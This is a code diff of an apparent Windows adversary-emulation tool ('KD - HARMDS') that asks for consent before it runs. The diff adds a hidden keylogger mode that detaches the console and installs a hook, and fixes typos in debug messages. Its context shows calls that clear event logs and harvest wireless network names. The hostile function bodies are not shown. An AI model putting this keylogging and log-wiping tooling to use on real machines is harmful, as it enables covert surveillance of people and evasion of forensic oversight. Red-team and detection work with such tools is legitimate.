@@ -19,7 +19,17 @@ BOOL disclaimer() {
 	return TRUE;
 }
 
-int main() {
+int main(int argc, char* argv[]) {
+
+	////////////////////////////
+	//  Start the Keylogger   //
+	////////////////////////////
+
+	if (argc > 1) { // If the program is run with the -keylogger argument, it will run the keylogger function instead of the main function
+		FreeConsole();
+		InstallHook();
+		return 0;
+	}
 	////////////////////////////
 	// Setting up the program //
 	////////////////////////////
@@ -52,7 +62,7 @@ int main() {
 		OutputDebugStringW(L"[KD - HARMDS] User did not agree to run the program\n");
 		return 0;
 	}
-	OutputDebugStringW(L"[KD - HARMDS] User did agree to run the program... Begining the fun part!\n");
+	OutputDebugStringW(L"[KD - HARMDS] User did agree to run the program... Beginning the fun part!\n");
 
 	//////////////////////////////
 	// Program startup sequence //
@@ -89,7 +99,7 @@ int main() {
 	eventWipe();
 
 	// ETW time - grabs information about connected wireless networks
-	OutputDebugStringW(L"[KD - HARMDS] Begining the ETW session to grab network SSIDs (T1218)");
+	OutputDebugStringW(L"[KD - HARMDS] Beginning the ETW session to grab network SSIDs (T1218)");
 	std::thread etwThread;
 	etwThread = std::thread(StartEtwSession);
 	Sleep(500);
